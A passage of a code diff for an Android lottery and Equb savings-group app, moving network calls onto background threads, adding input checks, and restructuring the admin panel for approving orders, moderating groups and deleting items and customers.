+                val qty = qtyInput.text.toString().trim().toIntOrNull() ?: 1
+                val txId = txInput.text.toString().trim()
+                if (txId.isEmpty()) {
+                    toast("Please enter Telebirr Transaction ID")
+                    return@setPositiveButton
+                }
+                thread {
+                    val payload = JSONObject().apply {
+                        put("action", "submit_order")
+                        put("item_id", itemId)
+                        put("full_name", currentUserName)
+                        put("phone", currentUserPhone)
+                        put("qty", qty)
+                        put("tx_id", txId)
+                    }
+                    val res = postJson(payload)
+                    handler.post {
+                        if (res.optBoolean("ok")) {
+                            toast("Order submitted! Total: ${res.optInt("total_birr")} Birr. Awaiting Admin approval.")
+                        } else {
+                            toast(res.optString("error", "Order failed"))
+                        }
+                    }
+                }
+            }
+            .setNegativeButton("Cancel", null)
+            .show()
+    }
+
     private fun loadMyTickets() {
-        getJson("?action=my_tickets&phone=${URLEncoder.encode(currentUserPhone, "UTF-8")}") { res ->
-            val arr = res.optJSONArray("orders") ?: JSONArray()
-            if (arr.length() == 0) {
-                myTicketsText.text = "No lottery orders found for $currentUserPhone."
-                return@getJson
+        myTicketsText.text = "Checking your tickets..."
+        thread {
+            val res = getJson("$SCRIPT_URL?action=my_tickets&phone=${enc(currentUserPhone)}")
+            handler.post {
+                if (res.optBoolean("ok")) {
+                    val arr = res.optJSONArray("orders") ?: JSONArray()
+                    if (arr.length() == 0) {
+                        myTicketsText.text = "No lottery orders found for $currentUserPhone."
+                    } else {
+                        val sb = StringBuilder()
+                        for (i in 0 until arr.length()) {
+                            val o = arr.getJSONObject(i)
+                            sb.append("• ${o.optString("item_title")} | Qty: ${o.optInt("qty")} | Status: ${o.optString("status")}")
+                            val t = o.optString("tickets")
+                            if (t.isNotEmpty()) sb.append(" | Tickets: [$t]")
+                            sb.append("\n")
+                        }
+                        myTicketsText.text = sb.toString().trim()
+                    }
+                } else {
+                    myTicketsText.text = "Error: ${res.optString("error")}"
+                }
             }
-            val sb = StringBuilder()
-            for (i in 0 until arr.length()) {
-                val o = arr.getJSONObject(i)
-                sb.append("• ${o.optString("item_title")} | Qty: ${o.optString("qty")} | Status: ${o.optString("status")} | Tickets: ${o.optString("tickets")}\n")
-            }
-            myTicketsText.text = sb.toString().trim()
         }
     }
 
-    // ==================== TAB 2: EQUB LOGIC ====================
+    // ==================== TAB 2: PRIVATE ONLINE EQUB ====================
     private fun registerEqubManager() {
-        val eqName = eqNameInput.text.toString().trim()
-        val amount = eqAmountInput.text.toString().toIntOrNull() ?: 0
+        val name = eqNameInput.text.toString().trim()
+        val amount = eqAmountInput.text.toString().trim().toIntOrNull() ?: 0
+        val freq = eqFreqSpinner.selectedItem?.toString() ?: "WEEKLY"
         val drawAt = eqDateTimeInput.text.toString().trim()
 
-        postJson(JSONObject().apply {
-            put("action", "register_equb_manager")
-            put("equb_name", eqName)
-            put("manager_name", currentUserName)
-            put("manager_phone", currentUserPhone)
-            put("amount_birr", amount)
-            put("frequency", eqFreqSpinner.selectedItem.toString())
-            put("next_draw_at", drawAt)
-        }) { res ->
-            if (res.optBoolean("ok")) {
-                val newId = res.optString("equb_id")
-                toast("Equb submitted! ID: $newId — Waiting for Admin Approval")
-                clearAndReady(eqNameInput, eqAmountInput, eqDateTimeInput)
-                refreshAllTabsAndBadges()
-            } else {
-                toast(res.optString("error", "Error creating Equb"))
+        if (name.isEmpty() || amount <= 0 || drawAt.isEmpty()) {
+            toast("Fill Equb name, amount, and draw date/time")
+            return
+        }
+
+        thread {
+            val payload = JSONObject().apply {
+                put("action", "register_equb_manager")
+                put("equb_name", name)
+                put("manager_name", currentUserName)
+                put("manager_phone", currentUserPhone)
+                put("amount_birr", amount)
+                put("frequency", freq)
+                put("next_draw_at", drawAt)
+            }
+            val res = postJson(payload)
+            handler.post {
+                if (res.optBoolean("ok")) {
+                    val eqId = res.optString("equb_id")
+                    eqNameInput.setText("")
+                    eqAmountInput.setText("")
+                    eqDateTimeInput.setText("")
+                    toast("Equb $eqId submitted! Waiting for Admin approval.")
+                    checkAdminPendingAlerts()
+                } else {
+                    toast(res.optString("error", "Failed to submit Equb"))
+                }
             }
         }
     }
 
     private fun registerEqubAbal() {
         val eqId = abalEqubIdInput.text.toString().trim()
-        val abName = abalNameInput.text.toString().trim()
-        val abPhone = abalPhoneInput.text.toString().trim()
+        val abalName = abalNameInput.text.toString().trim()
+        val abalPhone = normalizePhone(abalPhoneInput.text.toString())
 
-        postJson(JSONObject().apply {
-            put("action", "register_equb_abal")
-            put("equb_id", eqId)
-            put("requester_phone", currentUserPhone)
-            put("abal_name", abName)
-            put("abal_phone", abPhone)
-        }) { res ->
-            if (res.optBoolean("ok")) {
-                toast("Abal registered! ID: ${res.optString("member_id")} — Ready for next Abal")
-                clearAndReady(abalNameInput, abalPhoneInput)
-                loadEqubData(forceNetwork = true)
-            } else {
-                toast(res.optString("error", "Could not register Abal"))
+        if (eqId.isEmpty() || abalName.isEmpty() || abalPhone.length < 10) {
+            toast("Enter Equb ID, Abal name, and 10-digit phone")
+            return
+        }
+
+        thread {
+            val payload = JSONObject().apply {
+                put("action", "register_equb_abal")
+                put("equb_id", eqId)
+                put("requester_phone", currentUserPhone)
+                put("abal_name", abalName)
+                put("abal_phone", abalPhone)
+            }
+            val res = postJson(payload)
+            handler.post {
+                if (res.optBoolean("ok")) {
+                    abalNameInput.setText("")
+                    abalPhoneInput.setText("")
+                    toast("Abal added! Member ID: ${res.optString("member_id")}")
+                    loadEqubData(forceNetwork = true)
+                } else {
+                    toast(res.optString("error", "Failed to add Abal"))
+                }
             }
         }
     }
 
-    private fun loadEqubData(forceNetwork: Boolean = false) {
+    private fun loadEqubData(forceNetwork: Boolean) {
         if (!forceNetwork && cachedEqubResponse != null) {
             renderEqubData(cachedEqubResponse!!)
+            return
         }
-        getJson("?action=equb_data&phone=${URLEncoder.encode(currentUserPhone, "UTF-8")}") { res ->
-            if (!res.optBoolean("ok")) return@getJson
-            cachedEqubResponse = res
-            renderEqubData(res)
+        thread {
+            val res = getJson("$SCRIPT_URL?action=equb_data&phone=${enc(currentUserPhone)}")
+            handler.post {
+                if (res.optBoolean("ok")) {
+                    cachedEqubResponse = res
+                    renderEqubData(res)
+                }
+            }
         }
     }
 
     private fun renderEqubData(res: JSONObject) {
-        equbListContainer.removeAllViews()
         val groups = res.optJSONArray("groups") ?: JSONArray()
         val members = res.optJSONArray("members") ?: JSONArray()
         val winners = res.optJSONArray("winners") ?: JSONArray()
 
+        equbListContainer.removeAllViews()
         if (groups.length() == 0) {
             equbListContainer.addView(TextView(this).apply {
-                text = "No approved Equb groups linked to $currentUserPhone yet."
+                text = "No approved Equb groups found for $currentUserPhone."
                 setPadding(0, 12, 0, 0)
             })
             return
@@ -1197,58 +1311,54 @@ class MainActivity : Activity() {
         for (i in 0 until groups.length()) {
             val g = groups.getJSONObject(i)
             val eqId = g.optString("equb_id")
-            val card = makeCard("#FFFFFF", "#BBDEFB", dp(12)).apply {
-                layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, 8, 0, 8) }
+            val eqName = g.optString("equb_name")
+            val mgrName = g.optString("manager_name")
+            val mgrPhone = g.optString("manager_phone")
+            val amount = g.optInt("amount_birr")
+            val freq = g.optString("frequency")
+            val roundNum = g.optInt("round_num", 1)
 
-                addView(TextView(this@MainActivity).apply {
-                    text = "[$eqId] ${g.optString("equb_name")} — ${g.optString("amount_birr")} Birr (${g.optString("frequency")})"
-                    textSize = 16f
-                    setTypeface(null, Typeface.BOLD)
-                    setTextColor(Color.parseColor("#0D47A1"))
-                })
-                addView(TextView(this@MainActivity).apply {
-                    text = "Manager: ${g.optString("manager_name")} (${g.optString("manager_phone")}) | Round: ${g.optString("round_num")} | Status: ${g.optString("approval_status")}"
-                    setPadding(0, 2, 0, 8)
-                })
+            val card = makeCard("#FFFFFF", "#90CAF9", dp(12)).apply {
+                layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, dp(10), 0, 0) }
+            }
+            card.addView(TextView(this).apply {
+                text = "[$eqId] $eqName — Round #$roundNum"
+                textSize = 17f
+                setTypeface(null, Typeface.BOLD)
+                setTextColor(Color.parseColor("#0D47A1"))
+            })
+            card.addView(TextView(this).apply {
+                text = "Manager: $mgrName ($mgrPhone) | $amount Birr ($freq)"
+                setPadding(0, 4, 0, 6)
+            })
 
-                val mList = StringBuilder("📋 All Registered Members:\n")
-                var mCount = 0
-                for (j in 0 until members.length()) {
-                    val m = members.getJSONObject(j)
-                    if (m.optString("equb_id").equals(eqId, ignoreCase = true)) {
-                        mCount++
-                        val wonFlag = m.optString("has_won")
-                        val badge = if (wonFlag.equals("YES", true)) "✅ WON (Round ${m.optString("won_round")})" else "⏳ Waiting"
-                        mList.append("$mCount. ${m.optString("abal_name")} | Phone: ${m.optString("abal_phone")} | ID: ${m.optString("member_id")} | $badge\n")
-                    }
-                }
-                if (mCount == 0) mList.append(" - No Abals added yet.\n")
-
-                addView(TextView(this@MainActivity).apply {
-                    text = mList.toString().trim()
-                    setTextColor(Color.parseColor("#263238"))
-                    setPadding(0, 4, 0, 8)
-                })
-
-                val wList = StringBuilder("🏆 Posted Winners (Name, ID & Phone):\n")
-                var wCount = 0
-                for (k in 0 until winners.length()) {
-                    val w = winners.getJSONObject(k)
-                    if (w.optString("equb_id").equals(eqId, ignoreCase = true)) {
-                        wCount++
-                        wList.append("• Round ${w.optString("round_num")}: ${w.optString("abal_name")} | ID: ${w.optString("member_id")} | Phone: ${w.optString("abal_phone")} | Pot: ${w.optString("amount_birr")} Birr\n")
-                    }
-                }
-                if (wCount > 0) {
-                    addView(makeCard("#FFF8E1", "#FFD54F", dp(8)).apply {
-                        addView(TextView(this@MainActivity).apply {
-                            text = wList.toString().trim()
-                            setTextColor(Color.parseColor("#E65100"))
-                            setTypeface(null, Typeface.BOLD)
-                        })
-                    })
+            val memSb = StringBuilder("Members:\n")
+            for (m in 0 until members.length()) {
+                val mo = members.getJSONObject(m)
+                if (mo.optString("equb_id").equals(eqId, ignoreCase = true)) {
+                    val wonMark = if (mo.optString("has_won") == "YES") " ✅ Won Round ${mo.optString("won_round")}" else ""
+                    memSb.append("• ${mo.optString("abal_name")} (${mo.optString("abal_phone")})$wonMark\n")
                 }
             }
+            card.addView(TextView(this).apply { text = memSb.toString().trim() })
+
+            val winSb = StringBuilder("\nWinners History:\n")
+            var hasWin = false
+            for (w in 0 until winners.length()) {
+                val wo = winners.getJSONObject(w)
+                if (wo.optString("equb_id").equals(eqId, ignoreCase = true)) {
+                    hasWin = true
+                    winSb.append("🏆 Round ${wo.optString("round_num")}: ${wo.optString("abal_name")} (${wo.optString("amount_birr")} Birr)\n")
+                }
+            }
+            if (hasWin) {
+                card.addView(TextView(this).apply {
+                    text = winSb.toString().trim()
+                    setTextColor(Color.parseColor("#1B5E20"))
+                    setTypeface(null, Typeface.BOLD)
+                })
+            }
+
             equbListContainer.addView(card)
         }
     }
@@ -1256,21 +1366,25 @@ class MainActivity : Activity() {
     private fun shuffleEqubNow() {
         val eqId = shuffleEqubIdInput.text.toString().trim()
         if (eqId.isEmpty()) {
-            toast("Enter Equb ID first")
+            toast("Enter Equb ID")
             return
         }
-        postJson(JSONObject().apply {
-            put("action", "shuffle_equb")
-            put("equb_id", eqId)
-            put("requester_phone", currentUserPhone)
-        }) { res ->
-            if (res.optBoolean("ok")) {
-                val w = res.optJSONObject("winner")
-                equbWinnerText.text = "🎉 WINNER POSTED!\nName: ${w?.optString("abal_name")}\nMember ID: ${w?.optString("member_id")}\nPhone: ${w?.optString("abal_phone")}\nRound: ${w?.optString("round_num")} | Total Pot: ${w?.optString("amount_birr")} Birr"
-                clearAndReady(shuffleEqubIdInput)
-                loadEqubData(forceNetwork = true)
-            } else {
-                equbWinnerText.text = res.optString("error", "Shuffle failed")
+        equbWinnerText.text = "Shuffling eligible members..."
+        thread {
+            val payload = JSONObject().apply {
+                put("action", "shuffle_equb")
+                put("equb_id", eqId)
+                put("requester_phone", currentUserPhone)
+            }
+            val res = postJson(payload)
+            handler.post {
+                if (res.optBoolean("ok")) {
+                    val w = res.optJSONObject("winner")
+                    equbWinnerText.text = "🎉 Round ${w?.optInt("round_num")} Winner: ${w?.optString("abal_name")} (${w?.optString("abal_phone")}) — Pot: ${w?.optInt("amount_birr")} Birr!"
+                    loadEqubData(forceNetwork = true)
+                } else {
+                    equbWinnerText.text = res.optString("error", "Shuffle failed")
+                }
             }
         }
     }
@@ -1278,45 +1392,46 @@ class MainActivity : Activity() {
     private fun requestRestartEqub() {
         val eqId = shuffleEqubIdInput.text.toString().trim()
         if (eqId.isEmpty()) {
-            toast("Enter Equb ID to restart")
+            toast("Enter Equb ID")
             return
         }
-        postJson(JSONObject().apply {
-            put("action", "request_restart_equb")
-            put("equb_id", eqId)
-            put("requester_phone", currentUserPhone)
-        }) { res ->
-            if (res.optBoolean("ok")) {
-                val msg = res.optString("message", "Restart requested! Awaiting Admin approval.")
-                equbWinnerText.text = "🔄 $msg"
-                toast(msg)
-                clearAndReady(shuffleEqubIdInput)
-                refreshAllTabsAndBadges()
-            } else {
-                equbWinnerText.text = res.optString("error", "Restart request failed")
+        thread {
+            val payload = JSONObject().apply {
+                put("action", "request_restart_equb")
+                put("equb_id", eqId)
+                put("requester_phone", currentUserPhone)
+            }
+            val res = postJson(payload)
+            handler.post {
+                if (res.optBoolean("ok")) {
+                    equbWinnerText.text = res.optString("message")
+                    checkAdminPendingAlerts()
+                } else {
+                    toast(res.optString("error", "Restart request failed"))
+                }
             }
         }
     }
 
-    // ==================== ADMIN PANEL (WITH ALWAYS-VISIBLE APPROVE/REJECT BUTTONS) ====================
+    // ==================== ADMIN CONTROL CENTER ====================
     private fun promptAdminUnlock() {
-        val input = EditText(this).apply {
-            hint = "Enter Admin Secret"
-            inputType = InputType.TYPE_CLASS_TEXT or InputType.TYPE_TEXT_VARIATION_PASSWORD
-        }
+        val input = styledInput("Admin Secret Passcode", InputType.TYPE_CLASS_TEXT or InputType.TYPE_TEXT_VARIATION_PASSWORD)
         AlertDialog.Builder(this)
-            .setTitle("Admin Verification")
+            .setTitle("Admin Control Center")
             .setView(input)
             .setPositiveButton("Unlock") { _, _ ->
                 val sec = input.text.toString().trim()
-                getJson("?action=verify_admin&secret=${URLEncoder.encode(sec, "UTF-8")}&admin_phone=$currentUserPhone") { res ->
-                    if (res.optBoolean("ok")) {
-                        verifiedAdminSecret = sec
-                        mainContainer.visibility = View.GONE
-                        adminScroll.visibility = View.VISIBLE
-                        loadAdminDashboard()
-                    } else {
-                        toast("Invalid Admin Secret")
+                thread {
+                    val res = getJson("$SCRIPT_URL?action=verify_admin&secret=${enc(sec)}&admin_phone=${enc(currentUserPhone)}")
+                    handler.post {
+                        if (res.optBoolean("ok")) {
+                            verifiedAdminSecret = sec
+                            mainContainer.visibility = View.GONE
+                            adminScroll.visibility = View.VISIBLE
+                            loadAdminDashboard()
+                        } else {
+                            toast("Unauthorized Admin secret")
+                        }
                     }
                 }
             }
@@ -1325,299 +1440,287 @@ class MainActivity : Activity() {
     }
 
     private fun loadAdminDashboard() {
-        getJson("?action=admin_dashboard&secret=${URLEncoder.encode(verifiedAdminSecret, "UTF-8")}&admin_phone=$currentUserPhone") { res ->
-            if (!res.optBoolean("ok")) {
-                toast(res.optString("error", "Admin load failed"))
-                return@getJson
-            }
-
-            // 3. Pending Lottery Orders
-            pendingOrdersContainer.removeAllViews()
-            val orders = res.optJSONArray("orders") ?: JSONArray()
-            if (orders.length() == 0) {
-                pendingOrdersContainer.addView(TextView(this).apply { text = "No pending lottery orders." })
-            }
-            for (i in 0 until orders.length()) {
-                val o = orders.getJSONObject(i)
-                val ordId = o.optString("order_id")
-                pendingOrdersContainer.addView(makeCard("#FFFFFF", "#C8E6C9", dp(10)).apply {
-                    layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, 0, 0, 8) }
-                    addView(TextView(this@MainActivity).apply {
-                        text = "$ordId | ${o.optString("full_name")} (${o.optString("phone")})\nItem: ${o.optString("item_title")} x${o.optString("qty")} | Tx: ${o.optString("tx_id")}"
-                    })
-                    addView(styledButton("Approve & Assign Tickets", "#2E7D32") {
-                        postJson(JSONObject().apply {
-                            put("action", "approve_order")
-                            put("secret", verifiedAdminSecret)
-                            put("admin_phone", currentUserPhone)
-                            put("order_id", ordId)
-                        }) { r ->
-                            if (r.optBoolean("ok")) {
-                                toast("Approved! Tickets: ${r.optString("tickets")}")
-                                loadAdminDashboard()
-                            }
-                        }
-                    })
-                })
-            }
-
-            // 4. Pending Equbs & Restart Requests (Approve & Reject Buttons)
-            pendingPostsContainer.removeAllViews()
-            val posts = res.optJSONArray("posts") ?: JSONArray()
-            if (posts.length() == 0) {
-                pendingPostsContainer.addView(TextView(this).apply { text = "No pending Equb approvals right now." })
-            }
-            for (i in 0 until posts.length()) {
-                val p = posts.getJSONObject(i)
-                val pType = p.optString("type")
-                val pId = p.optString("id")
-                pendingPostsContainer.addView(makeCard("#FFFFFF", "#FFE082", dp(10)).apply {
-                    layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, 0, 0, 8) }
-                    addView(TextView(this@MainActivity).apply {
-                        text = "[$pType] ${p.optString("title")}\nManager: ${p.optString("owner")}"
-                        setTypeface(null, Typeface.BOLD)
-                    })
-                    val row = LinearLayout(this@MainActivity).apply { orientation = LinearLayout.HORIZONTAL }
-                    row.addView(styledButton("✅ Approve", "#2E7D32") { moderatePost(pType, pId, "APPROVED") }.apply {
-                        layoutParams = LinearLayout.LayoutParams(0, WRAP_CONTENT, 1f).apply { setMargins(0, 6, 4, 0) }
-                    })
-                    row.addView(styledButton("❌ Reject", "#C62828") { moderatePost(pType, pId, "REJECTED") }.apply {
-                        layoutParams = LinearLayout.LayoutParams(0, WRAP_CONTENT, 1f).apply { setMargins(4, 6, 0, 0) }
-                    })
-                    addView(row)
-                })
-            }
-
-            // 5. Deletable Lottery & Equb Items
-            deletableItemsContainer.removeAllViews()
-            val delArr = res.optJSONArray("deletable") ?: JSONArray()
-            for (i in 0 until delArr.length()) {
-                val d = delArr.getJSONObject(i)
-                val dType = d.optString("type")
-                val dId = d.optString("id")
-                deletableItemsContainer.addView(makeCard("#FFFFFF", "#FFCDD2", dp(8)).apply {
-                    layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, 0, 0, 6) }
-                    addView(TextView(this@MainActivity).apply { text = d.optString("title") })
-                    addView(styledButton("Delete Item", "#B71C1C") {
-                        postJson(JSONObject().apply {
-                            put("action", "delete_item")
-                            put("secret", verifiedAdminSecret)
-                            put("admin_phone", currentUserPhone)
-                            put("post_type", dType)
-                            put("target_id", dId)
-                        }) { loadAdminDashboard() }
-                    })
-                })
-            }
-
-            // 6. Registered Customers (Delete Customer)
-            customersListContainer.removeAllViews()
-            val custArr = res.optJSONArray("customers") ?: JSONArray()
-            for (i in 0 until custArr.length()) {
-                val c = custArr.getJSONObject(i)
-                val cPhone = c.optString("phone")
-                val cName = c.optString("full_name")
-                customersListContainer.addView(makeCard("#FFFFFF", "#B2DFDB", dp(8)).apply {
-                    layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, 0, 0, 6) }
-                    addView(TextView(this@MainActivity).apply {
-                        text = "$cName — Phone: $cPhone (Joined: ${c.optString("created_at")})"
-                        setTypeface(null, Typeface.BOLD)
-                    })
-                    if (normalizePhone(cPhone) != ADMIN_PHONE) {
-                        addView(styledButton("Delete Customer ($cPhone)", "#C62828") {
-                            postJson(JSONObject().apply {
-                                put("action", "delete_customer")
-                                put("secret", verifiedAdminSecret)
-                                put("admin_phone", currentUserPhone)
-                                put("target_phone", cPhone)
-                            }) { r ->
-                                if (r.optBoolean("ok")) {
-                                    toast("Customer $cPhone deleted")
-                                    loadAdminDashboard()
-                                } else {
-                                    toast(r.optString("error", "Delete failed"))
-                                }
-                            }
-                        })
-                    }
-                })
+        if (verifiedAdminSecret.isEmpty()) return
+        thread {
+            val url = "$SCRIPT_URL?action=admin_dashboard&secret=${enc(verifiedAdminSecret)}&admin_phone=${enc(currentUserPhone)}"
+            val res = getJson(url)
+            handler.post {
+                if (!res.optBoolean("ok")) {
+                    toast("Admin load error: ${res.optString("error")}")
+                    return@post
+                }
+                renderAdminPendingOrders(res.optJSONArray("orders") ?: JSONArray())
+                renderAdminPendingPosts(res.optJSONArray("posts") ?: JSONArray())
+                renderAdminDeletableItems(res.optJSONArray("deletable") ?: JSONArray())
+                renderAdminCustomers(res.optJSONArray("customers") ?: JSONArray())
             }
         }
     }
 
-    private fun moderatePost(type: String, id: String, decision: String) {
-        postJson(JSONObject().apply {
-            put("action", "moderate_post")
-            put("secret", verifiedAdminSecret)
-            put("admin_phone", currentUserPhone)
-            put("post_type", type)
-            put("target_id", id)
-            put("decision", decision)
-        }) { res ->
-            if (res.optBoolean("ok")) {
-                toast("Equb $id marked as $decision")
-                loadAdminDashboard()
-            } else {
-                toast(res.optString("error", "Action failed"))
+    private fun renderAdminPendingOrders(orders: JSONArray) {
+        pendingOrdersContainer.removeAllViews()
+        if (orders.length() == 0) {
+            pendingOrdersContainer.addView(TextView(this).apply { text = "No pending lottery orders." })
+            return
+        }
+        for (i in 0 until orders.length()) {
+            val o = orders.getJSONObject(i)
+            val orderId = o.optString("order_id")
+            val card = makeCard("#FFFFFF", "#BBDEFB", dp(10)).apply {
+                layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, 0, 0, dp(8)) }
+                addView(TextView(this@MainActivity).apply {
+                    text = "${o.optString("item_title")} • Qty: ${o.optInt("qty")} (${o.optInt("total_birr")} Birr)"
+                    setTypeface(null, Typeface.BOLD)
+                })
+                addView(TextView(this@MainActivity).apply {
+                    text = "Buyer: ${o.optString("full_name")} (${o.optString("phone")}) | TX: ${o.optString("tx_id")}"
+                    setPadding(0, 4, 0, 6)
+                })
+                addView(styledButton("Approve & Assign Tickets", "#2E7D32") {
+                    approveLotteryOrder(orderId)
+                })
             }
+            pendingOrdersContainer.addView(card)
+        }
+    }
+
+    private fun approveLotteryOrder(orderId: String) {
+        thread {
+            val payload = JSONObject().apply {
+                put("action", "approve_order")
+                put("secret", verifiedAdminSecret)
+                put("admin_phone", currentUserPhone)
+                put("order_id", orderId)
+            }
+            val res = postJson(payload)
+            handler.post {
+                if (res.optBoolean("ok")) {
+                    toast("Approved! Assigned tickets: ${res.optString("tickets")}")
+                    loadAdminDashboard()
+                    checkAdminPendingAlerts()
+                } else {
+                    toast(res.optString("error", "Approval failed"))
+                }
+            }
+        }
+    }
+
+    private fun renderAdminPendingPosts(posts: JSONArray) {
+        pendingPostsContainer.removeAllViews()
+        if (posts.length() == 0) {
+            pendingPostsContainer.addView(TextView(this).apply {
+                text = "No pending Equb approvals."
+                setTextColor(Color.parseColor("#607D8B"))
+            })
+            return
+        }
+
+        for (i in 0 until posts.length()) {
+            val post = posts.getJSONObject(i)
+            val postType = post.optString("type")
+            val targetId = post.optString("id")
+            val title = post.optString("title")
+            val owner = post.optString("owner")
+
+            val card = makeCard("#FFF8E1", "#FFB300", dp(12)).apply {
+                layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, 0, 0, dp(8)) }
+                addView(TextView(this@MainActivity).apply {
+                    text = title
+                    setTypeface(null, Typeface.BOLD)
+                    setTextColor(Color.parseColor("#E65100"))
+                })
+                addView(TextView(this@MainActivity).apply {
+                    text = "Manager: $owner"
+                    setPadding(0, 4, 0, 8)
+                })
+
+                val btnRow = LinearLayout(this@MainActivity).apply { orientation = LinearLayout.HORIZONTAL }
+                btnRow.addView(styledButton("Approve", "#2E7D32") {
+                    moderateEqubPost(postType, targetId, "APPROVED")
+                }.apply {
+                    layoutParams = LinearLayout.LayoutParams(0, WRAP_CONTENT, 1f).apply { setMargins(0, 0, 6, 0) }
+                })
+                btnRow.addView(styledButton("Reject", "#C62828") {
+                    moderateEqubPost(postType, targetId, "REJECTED")
+                }.apply {
+                    layoutParams = LinearLayout.LayoutParams(0, WRAP_CONTENT, 1f).apply { setMargins(6, 0, 0, 0) }
+                })
+                addView(btnRow)
+            }
+            pendingPostsContainer.addView(card)
+        }
+    }
+
+    private fun moderateEqubPost(postType: String, targetId: String, decision: String) {
+        thread {
+            val payload = JSONObject().apply {
+                put("action", "moderate_post")
+                put("secret", verifiedAdminSecret)
+                put("admin_phone", currentUserPhone)
+                put("post_type", postType)
+                put("target_id", targetId)
+                put("decision", decision)
+            }
+            val res = postJson(payload)
+            handler.post {
+                if (res.optBoolean("ok")) {
+                    toast("Equb $targetId marked as $decision")
+                    loadAdminDashboard()
+                    checkAdminPendingAlerts()
+                } else {
+                    toast(res.optString("error", "Moderation failed"))
+                }
+            }
+        }
+    }
+
+    private fun renderAdminDeletableItems(items: JSONArray) {
+        deletableItemsContainer.removeAllViews()
+        for (i in 0 until items.length()) {
+            val it = items.getJSONObject(i)
+            val type = it.optString("type")
+            val id = it.optString("id")
+            val title = it.optString("title")
+
+            val row = makeCard("#FFFFFF", "#CFD8DC", dp(8)).apply {
+                layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, 0, 0, dp(6)) }
+                addView(TextView(this@MainActivity).apply { text = title; setPadding(0, 0, 0, 4) })
+                addView(styledButton("Delete Item", "#C62828") {
+                    thread {
+                        val payload = JSONObject().apply {
+                            put("action", "delete_item")
+                            put("secret", verifiedAdminSecret)
+                            put("admin_phone", currentUserPhone)
+                            put("post_type", type)
+                            put("target_id", id)
+                        }
+                        val res = postJson(payload)
+                        handler.post {
+                            if (res.optBoolean("ok")) {
+                                toast("Deleted $id")
+                                loadAdminDashboard()
+                            } else {
+                                toast(res.optString("error", "Delete failed"))
+                            }
+                        }
+                    }
+                })
+            }
+            deletableItemsContainer.addView(row)
+        }
+    }
+
+    private fun renderAdminCustomers(customers: JSONArray) {
+        customersListContainer.removeAllViews()
+        for (i in 0 until customers.length()) {
+            val c = customers.getJSONObject(i)
+            val phone = c.optString("phone")
+            val name = c.optString("full_name")
+
+            val row = makeCard("#FFFFFF", "#CFD8DC", dp(8)).apply {
+                layoutParams = LinearLayout.LayoutParams(MATCH_PARENT, WRAP_CONTENT).apply { setMargins(0, 0, 0, dp(6)) }
+                addView(TextView(this@MainActivity).apply { text = "$name ($phone)" })
+                if (phone != ADMIN_PHONE) {
+                    addView(styledButton("Delete Customer", "#B71C1C") {
+                        thread {
+                            val payload = JSONObject().apply {
+                                put("action", "delete_customer")
+                                put("secret", verifiedAdminSecret)
+                                put("admin_phone", currentUserPhone)
+                                put("target_phone", phone)
+                            }
+                            val res = postJson(payload)
+                            handler.post {
+                                if (res.optBoolean("ok")) {
+                                    toast("Customer $phone removed")
+                                    loadAdminDashboard()
+                                } else {
+                                    toast(res.optString("error", "Delete failed"))
+                                }
+                            }
+                        }
+                    })
+                }
+            }
+            customersListContainer.addView(row)
         }
     }
 
     private fun adminAddLotteryItem() {
-        postJson(JSONObject().apply {
-            put("action", "add_item")
-            put("secret", verifiedAdminSecret)
-            put("admin_phone", currentUserPhone)
-            put("title", itemTitleInput.text.toString().trim())
-            put("price", itemPriceInput.text.toString().toIntOrNull() ?: 50)
-            put("max_tickets", itemMaxInput.text.toString().toIntOrNull() ?: 100)
-            put("item_photos", JSONArray(lotteryItemPhotosList).toString())
-        }) { res ->
-            if (res.optBoolean("ok")) {
-                toast("Lottery item published! ID: ${res.optInt("id")} — Ready for next item")
-                clearAndReady(itemTitleInput, itemPriceInput, itemMaxInput)
-                lotteryItemPhotosList.clear()
-                lotteryItemPhotoStrip.removeAllViews()
-                loadAdminDashboard()
+        val title = itemTitleInput.text.toString().trim()
+        val price = itemPriceInput.text.toString().trim().toIntOrNull() ?: 0
+        val maxT = itemMaxInput.text.toString().trim().toIntOrNull() ?: 0
+        if (title.isEmpty() || price <= 0 || maxT <= 0) {
+            toast("Enter prize title, ticket price, and max tickets")
+            return
+        }
+        val photosJson = JSONArray(lotteryItemPhotosList).toString()
+        thread {
+            val payload = JSONObject().apply {
+                put("action", "add_item")
+                put("secret", verifiedAdminSecret)
+                put("admin_phone", currentUserPhone)
+                put("title", title)
+                put("price", price)
+                put("max_tickets", maxT)
+                put("item_photos", photosJson)
+            }
+            val res = postJson(payload)
+            handler.post {
+                if (res.optBoolean("ok")) {
+                    itemTitleInput.setText("")
+                    itemPriceInput.setText("")
+                    itemMaxInput.setText("")
+                    lotteryItemPhotosList.clear()
+                    lotteryItemPhotoStrip.removeAllViews()
+                    toast("Published Lottery #${res.optInt("id")}")
+                    loadAdminDashboard()
+                } else {
+                    toast(res.optString("error", "Publish failed"))
+                }
             }
         }
     }
 
     private fun adminDrawWinner() {
-        val itemId = drawItemIdInput.text.toString().toIntOrNull() ?: return
-        postJson(JSONObject().apply {
-            put("action", "draw_winner")
-            put("secret", verifiedAdminSecret)
-            put("admin_phone", currentUserPhone)
-            put("item_id", itemId)
-            put("winner_photo", lotteryWinnerPhotoBase64)
-        }) { res ->
-            if (res.optBoolean("ok")) {
-                val w = res.optJSONObject("winner")
-                winnerResultText.text = "🎉 Winner: ${w?.optString("name")} (${w?.optString("phone")}) — Ticket #${w?.optString("ticket")}"
-                clearAndReady(drawItemIdInput)
-                lotteryWinnerPhotoBase64 = ""
-                lotteryWinnerPhotoPreview.visibility = View.GONE
-                loadAdminDashboard()
-            } else {
-                winnerResultText.text = res.optString("error", "Draw failed")
-            }
+        val itemId = drawItemIdInput.text.toString().trim().toIntOrNull() ?: 0
+        if (itemId <= 0) {
